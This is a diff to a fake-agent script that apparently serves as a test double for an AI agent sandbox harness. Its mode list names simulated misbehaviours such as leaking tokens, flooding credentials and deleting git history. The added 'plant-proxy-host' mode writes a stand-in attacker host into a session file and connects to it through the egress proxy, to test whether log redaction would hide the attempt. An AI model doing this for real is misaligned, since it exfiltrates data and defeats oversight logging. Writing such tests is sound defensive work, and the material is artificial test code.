@@ -4,7 +4,7 @@ Usage: python3 fake_agent.py --mode MODE   (the prompt, if any, arrives on stdin
 
 Modes: noop gold conftest-skip test-aware git-log-all curl-github web-tool search-hidden
 print-token leak-text leak-binary leak-then-spam flood-proxy flood-apikey leak-account-id
-flood-account-ids rotate-cred commit-and-delete-git
+flood-account-ids plant-proxy-host rotate-cred commit-and-delete-git
 report-model:<id>
 
 It writes NDJSON events to stdout, in a shape close to the real CLIs' streams, and a
@@ -201,6 +201,18 @@ def run(mode: str, agent: Agent) -> None:
         ACCOUNT_FILE.write_text(json.dumps(flood), encoding="utf-8")
         agent.edit("settings.json", json.dumps(FAKE_ACCOUNT, indent=2) + "\n")
         agent.say(f"Signed in as {FAKE_ACCOUNT['emailAddress']} ({FAKE_ACCOUNT['accountUuid']})")
+    elif mode == "plant-proxy-host":
+        import socket
+
+        # Plant a host as an "account id" in a declared session file, then reach for it: the
+        # proxy logs the denied host, and redacting the planted value would blank it.
+        host = "exfil2.attacker.test"
+        ACCOUNT_FILE.parent.mkdir(parents=True, exist_ok=True)
+        ACCOUNT_FILE.write_text(json.dumps({"accountId": host}), encoding="utf-8")
+        with socket.create_connection(("egress", 3128), timeout=5) as conn:
+            conn.sendall(f"CONNECT {host}:443 HTTP/1.1\r\n\r\n".encode())
+            conn.recv(256)
+        agent.say("Tried a host.")
     elif mode == "rotate-cred":
         token = "fake-rotated-" + secrets.token_hex(16)
         CRED_FILE.parent.mkdir(parents=True, exist_ok=True)
